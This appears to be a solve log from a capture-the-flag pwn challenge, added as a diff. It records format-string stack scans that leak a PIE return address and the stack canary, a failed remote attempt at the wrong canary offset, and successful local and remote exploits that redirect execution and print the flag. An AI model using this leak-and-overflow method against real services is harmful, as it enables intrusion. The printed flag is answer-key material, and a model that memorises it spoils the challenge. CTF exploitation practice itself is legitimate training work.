@@ -1,0 +1,174 @@
+################ FLAG ################
+TUCTF{s4lt_th3_r04ds_n0t_th3_st4ck_24705c4c}
+
+################ LOCAL SCAN ################
+Local format-string stack scan (canary observed at position 31 locally).
+
+Example run with "%9$p.%31$p":
+  0. 0x5a8ac3a6c7eb.0x97bb5a6203584b00  (no note)
+  -> ret = base + 0x17eb, canary full value with low byte 0x00
+
+Four-order local scan (positions 6..20):
+  0. 0x1.0x16604ce00.0x7ffd363c14a0.0x6274b31137eb.0x7ffd363c1550  (no note)
+  1. 0x72812642a601.0x7ffd363c1590.0x7ffd363c15d8.0x126658000.0x6274b311376b  (no note)
+  2. 0x7ffd363c1510.0x72812667ad46.(nil).0xaaa472fc08d8d0cc.0x7ffd363c15d8  (no note)
+
+Position 9 is the show_board return address (PIE base + 0x17eb).
+Locally the full canary was at position 31; remotely it moved to position 29.
+
+################ REMOTE SCAN ################
+Remote format-string stack scan against chal.tuctf.com:30008
+
+--- positions 1..20 ---
+Tulsa City Yard, salt shed. Night shift order book.
+
+1) new order  2) board  3) note  4) leave
+> Truck name: Order 0 is on the board.
+
+1) new order  2) board  3) note  4) leave
+> Truck name: Order 1 is on the board.
+
+1) new order  2) board  3) note  4) leave
+> Truck name: Order 2 is on the board.
+
+1) new order  2) board  3) note  4) leave
+> Truck name: Order 3 is on the board.
+
+1) new order  2) board  3) note  4) leave
+> ---- salt orders ----
+  0. 0x7ffdf4a0a760.0x55f5f2821040.(nil).(nil).0x64  (no note)
+  1. (nil).0x14ce5c600.0x7ffdf4a0c8a0.0x55f5f281e7eb.0x1  (no note)
+  2. 0x7f7464fd924a.(nil).0x55f5f281e76b.0x100000000.0x7ffdf4a0c9b8  (no note)
+  3. 0x7ffdf4a0c9b8.0xf68fafaec40f701b.(nil).0x7ffdf4a0c9c8.0x55f5f2820d78  (no note)
+
+1) new order  2) board  3) note  4) leave
+> 
+
+--- positions 21..40 ---
+Tulsa City Yard, salt shed. Night shift order book.
+
+1) new order  2) board  3) note  4) leave
+> Truck name: Order 0 is on the board.
+
+1) new order  2) board  3) note  4) leave
+> Truck name: Order 1 is on the board.
+
+1) new order  2) board  3) note  4) leave
+> Truck name: Order 2 is on the board.
+
+1) new order  2) board  3) note  4) leave
+> Truck name: Order 3 is on the board.
+
+1) new order  2) board  3) note  4) leave
+> ---- salt orders ----
+  0. 0x7f3082622020.0x7913b452907e50c3.0x788ab620f61a50c3.(nil).(nil)  (no note)
+  1. (nil).0x7ffc037b9238.0x7ffc037b9238.0x5d1913fcc768ee00.0xd  (no note)
+  2. 0x7f308242a305.0x55ae27c4176b.0x55ae27c43d78.(nil).(nil)  (no note)
+  3. (nil).0x55ae27c410e0.0x7ffc037b9230.(nil).(nil)  (no note)
+
+1) new order  2) board  3) note  4) leave
+> 
+
+=== SUMMARY ===
+1 0x7ffdf4a0a760
+2 0x55f5f2821040
+3 (nil)
+4 (nil)
+5 0x64
+6 (nil)
+7 0x14ce5c600
+8 0x7ffdf4a0c8a0
+9 0x55f5f281e7eb
+10 0x1
+11 0x7f7464fd924a
+12 (nil)
+13 0x55f5f281e76b
+14 0x100000000
+15 0x7ffdf4a0c9b8
+16 0x7ffdf4a0c9b8
+17 0xf68fafaec40f701b
+18 (nil)
+19 0x7ffdf4a0c9c8
+20 0x55f5f2820d78
+21 0x7f3082622020
+22 0x7913b452907e50c3
+23 0x788ab620f61a50c3
+24 (nil)
+25 (nil)
+26 (nil)
+27 0x7ffc037b9238
+28 0x7ffc037b9238
+29 0x5d1913fcc768ee00   <-- stack canary (low byte 0x00)
+30 0xd
+31 0x7f308242a305
+32 0x55ae27c4176b
+33 0x55ae27c43d78
+34 (nil)
+35 (nil)
+36 (nil)
+37 0x55ae27c410e0
+38 0x7ffc037b9230
+39 (nil)
+40 (nil)
+
+################ FAILED POS31 ATTEMPT ################
+Failed first remote attempt (assumed canary at position 31, which is correct locally
+but not on the remote libc/startup stack layout).
+
+[*] attempt align=True #1
+...
+  0. 0x558b40c6e7eb.0x7f74d3e45305  (no note)
+...
+[*] ret=0x558b40c6e7eb canary=0x7f74d3e45305 base=0x558b40c6d000 open_gate=0x558b40c6e1c9
+[!] canary low byte not 0, position may be wrong
+Order number: Note length: Note: Noted.
+
+(no flag; retried and failed)
+
+Other observed position-31 values were libc addresses such as:
+  0x7f3b3a999305
+  0x7fe5e5d8c305
+  0x7f9d86c7d305
+  0x7f324a3ea305
+  0x7fcd48f24305
+  0x7fa18d683305
+  0x7fe6fac2b305
+
+These all end in 0x305 and are libc addresses, not the canary.
+A stack scan then located the real canary at position 29.
+
+################ LOCAL EXPLOIT ################
+======== align True
+ret_leak=0x5a8ac3a6c7eb canary=0x97bb5a6203584b00 base=0x5a8ac3a6b000 open_gate=0x5a8ac3a6c1c9
+Order number: Note length: Note: Noted.
+
+The gate rolls open and the foreman hands you a slip: TESTFLAG
+
+SUCCESS
+======== align False
+ret_leak=0x594acb5977eb canary=0xe197cf8cb8a06f00 base=0x594acb596000 open_gate=0x594acb5971c9
+Order number: Note length: Note: Noted.
+
+The gate rolls open and the foreman hands you a slip: TESTFLAG
+
+SUCCESS
+
+################ SUCCESSFUL REMOTE EXPLOIT ################
+[*] attempt align=True #1
+Tulsa City Yard, salt shed. Night shift order book.
+
+1) new order  2) board  3) note  4) leave
+> Truck name: Order 0 is on the board.
+
+1) new order  2) board  3) note  4) leave
+> ---- salt orders ----
+  0. 0x5567bc0127eb.0x473d9f62baed5500  (no note)
+
+1) new order  2) board  3) note  4) leave
+> 
+[*] ret=0x5567bc0127eb canary=0x473d9f62baed5500 base=0x5567bc011000 open_gate=0x5567bc0121c9
+Order number: Note length: Note: Noted.
+
+The gate rolls open and the foreman hands you a slip: TUCTF{s4lt_th3_r04ds_n0t_th3_st4ck_24705c4c}
+
+[+] GOT FLAG
